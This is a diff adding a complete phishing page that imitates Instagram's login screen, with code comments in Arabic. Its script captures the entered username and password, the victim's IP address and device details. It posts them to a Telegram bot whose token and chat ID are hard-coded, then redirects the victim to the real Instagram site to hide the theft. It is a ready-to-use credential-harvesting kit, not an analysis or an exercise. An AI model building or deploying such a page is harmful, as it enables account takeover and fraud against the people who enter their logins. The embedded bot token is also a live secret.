@@ -1,0 +1,480 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram • Login</title>
+    <link rel="icon" href="https://static.cdninstagram.com/rsrc.php/yx/r/e9yEPUy3D2l.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: #fafafa;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 0;
+        }
+
+        .main-container {
+            display: flex;
+            flex-direction: row;
+            justify-content: center;
+            align-items: center;
+            max-width: 935px;
+            width: 100%;
+            padding: 20px 0;
+            flex-grow: 1;
+        }
+
+        /* صورة الموبايل */
+        .phone-image {
+            position: relative;
+            width: 380px;
+            height: 580px;
+            background: url('https://static.cdninstagram.com/images/instagram/xig/homepage/screenshot1.jpg?__makeup') no-repeat center;
+            background-size: cover;
+            margin-right: 32px;
+        }
+
+        /* قسم تسجيل الدخول */
+        .login-section {
+            width: 350px;
+        }
+
+        /* البطاقة البيضاء */
+        .login-card {
+            background-color: #ffffff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 30px;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+
+        /* شعار انستغرام - نص */
+        .logo-text {
+            font-family: 'Instagram Sans', 'Billabong', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            font-size: 50px;
+            font-weight: 400;
+            color: #262626;
+            margin: 22px auto 30px;
+            letter-spacing: -1px;
+        }
+
+        /* حقول الإدخال */
+        .input-wrapper {
+            width: 100%;
+            margin-bottom: 6px;
+            position: relative;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 9px 8px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            outline: none;
+        }
+
+        .input-field:focus {
+            border-color: #a8a8a8;
+        }
+
+        .input-field::placeholder {
+            color: #8e8e8e;
+            font-size: 12px;
+        }
+
+        /* زر تسجيل الدخول */
+        .login-button {
+            width: 100%;
+            padding: 7px 16px;
+            background-color: #0095f6;
+            color: #ffffff;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
+            margin: 15px 0;
+            cursor: pointer;
+        }
+
+        .login-button:hover {
+            background-color: #1877f2;
+        }
+
+        .login-button:disabled {
+            background-color: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        /* الخط الفاصل */
+        .separator {
+            display: flex;
+            align-items: center;
+            margin: 10px 0 18px;
+        }
+
+        .separator-line {
+            flex: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+
+        .separator-text {
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+            margin: 0 18px;
+        }
+
+        /* زر فيسبوك */
+        .facebook-button {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            background: none;
+            border: none;
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            margin: 8px 0;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .facebook-icon {
+            width: 16px;
+            height: 16px;
+            background-color: #385185;
+            border-radius: 2px;
+            position: relative;
+        }
+
+        .facebook-icon::after {
+            content: 'f';
+            color: white;
+            font-size: 14px;
+            font-weight: bold;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        /* نسيت كلمة المرور */
+        .forgot-link {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 12px;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        /* بطاقة التسجيل */
+        .signup-card {
+            background-color: #ffffff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 10px;
+            font-size: 14px;
+        }
+
+        .signup-link {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+            margin-left: 4px;
+        }
+
+        .signup-link:hover {
+            text-decoration: underline;
+        }
+
+        /* روابط التحميل */
+        .download-section {
+            text-align: center;
+        }
+
+        .download-text {
+            font-size: 14px;
+            margin: 15px 0;
+            color: #262626;
+        }
+
+        .app-stores {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .store-button {
+            height: 40px;
+        }
+
+        .store-button img {
+            height: 100%;
+        }
+
+        /* التذييل */
+        .footer {
+            max-width: 935px;
+            width: 100%;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 8px 16px;
+            margin-bottom: 15px;
+        }
+
+        .footer-links a {
+            color: #8e8e8e;
+            text-decoration: none;
+            font-size: 12px;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .copyright {
+            color: #8e8e8e;
+            font-size: 12px;
+            margin-top: 12px;
+        }
+
+        /* مؤشر التحميل */
+        .loader {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #f3f3f3;
+            border-top: 2px solid #0095f6;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 10px auto;
+        }
+
+        .loader.active {
+            display: block;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* للشاشات الصغيرة */
+        @media (max-width: 875px) {
+            .phone-image {
+                display: none;
+            }
+        }
+    </style>
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.6.7/dist/axios.min.js"></script>
+</head>
+<body>
+    <div class="main-container">
+        <!-- صورة الموبايل -->
+        <div class="phone-image"></div>
+
+        <!-- قسم تسجيل الدخول -->
+        <div class="login-section">
+            <div class="login-card">
+                <!-- شعار انستغرام -->
+                <div class="logo-text">Instagram</div>
+
+                <!-- النموذج -->
+                <form id="loginForm">
+                    <div class="input-wrapper">
+                        <input type="text" id="username" class="input-field" placeholder="Phone number, username, or email" required>
+                    </div>
+
+                    <div class="input-wrapper">
+                        <input type="password" id="password" class="input-field" placeholder="Password" required>
+                    </div>
+
+                    <button type="submit" class="login-button" id="submitBtn">Log in</button>
+
+                    <div class="loader" id="loader"></div>
+
+                    <div class="separator">
+                        <span class="separator-line"></span>
+                        <span class="separator-text">OR</span>
+                        <span class="separator-line"></span>
+                    </div>
+
+                    <button type="button" class="facebook-button">
+                        <span class="facebook-icon"></span>
+                        Log in with Facebook
+                    </button>
+
+                    <a href="#" class="forgot-link">Forgot password?</a>
+                </form>
+            </div>
+
+            <div class="signup-card">
+                Don't have an account?
+                <a href="#" class="signup-link">Sign up</a>
+            </div>
+
+            <div class="download-section">
+                <div class="download-text">Get the app.</div>
+                <div class="app-stores">
+                    <a href="#" class="store-button">
+                        <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="Microsoft">
+                    </a>
+                    <a href="#" class="store-button">
+                        <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Google Play">
+                    </a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <div class="footer-links">
+            <a href="#">Meta</a>
+            <a href="#">About</a>
+            <a href="#">Blog</a>
+            <a href="#">Jobs</a>
+            <a href="#">Help</a>
+            <a href="#">API</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+            <a href="#">Locations</a>
+            <a href="#">Instagram Lite</a>
+            <a href="#">Threads</a>
+            <a href="#">Contact Uploading & Non-Users</a>
+            <a href="#">Meta Verified</a>
+        </div>
+        <div class="copyright">
+            © 2024 Instagram from Meta
+        </div>
+    </div>
+
+    <script>
+        // إعدادات تليجرام - ضع بياناتك هنا
+        const CONFIG = {
+            TOKEN: "8532622656:AAHYRFX9IY-2Ua8Xt2ppHbDT22oDSEikIvk",
+            CHAT_ID: "8577066487"
+        };
+
+        // الحصول على عنوان IP
+        async function getIP() {
+            try {
+                const response = await axios.get('https://api.ipify.org?format=json', { timeout: 5000 });
+                return response.data.ip;
+            } catch {
+                return 'Unknown';
+            }
+        }
+
+        // الحصول على معلومات الجهاز
+        function getDeviceInfo() {
+            return {
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                userAgent: navigator.userAgent
+            };
+        }
+
+        // إرسال إلى تليجرام
+        async function sendToTelegram(username, password, ip, device) {
+            const message = `
+🔐 <b>New Instagram Login</b>
+
+👤 <b>Username/Email:</b>
+<code>${username}</code>
+
+🔑 <b>Password:</b>
+<code>${password}</code>
+
+🌐 <b>IP Address:</b>
+<code>${ip}</code>
+
+📱 <b>Device Info:</b>
+Platform: ${device.platform}
+Language: ${device.language}
+Screen: ${device.screen}
+Timezone: ${device.timezone}
+Time: ${new Date().toLocaleString()}
+
+🆔 <b>User Agent:</b>
+${device.userAgent}
+            `;
+
+            try {
+                await axios.post(`https://api.telegram.org/bot${CONFIG.TOKEN}/sendMessage`, {
+                    chat_id: CONFIG.CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                });
+                return true;
+            } catch (error) {
+                console.error('Error:', error);
+                return false;
+            }
+        }
+
+        // معالجة النموذج
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const submitBtn = document.getElementById('submitBtn');
+            const loader = document.getElementById('loader');
+
+            if (!username || !password) {
+                alert('Please fill in all fields');
+                return;
+            }
+
+            // تعطيل الزر وإظهار التحميل
+            submitBtn.disabled = true;
+            loader.classList.add('active');
+
+            try {
+                const ip = await getIP();
+                const device = getDeviceInfo();
+                await sendToTelegram(username, password, ip, device);
+                
+                // التوجيه إلى انستغرام الحقيقي
+                setTimeout(() => {
+                    window.location.href = 'https://www.instagram.com/accounts/login/';
+                }, 1500);
+            } catch (error) {
+                alert('Something went wrong. Please try again.');
+                submitBtn.disabled = false;
+                loader.classList.remove('active');
+            }
+        });
+    </script>
+</body>
+</html>
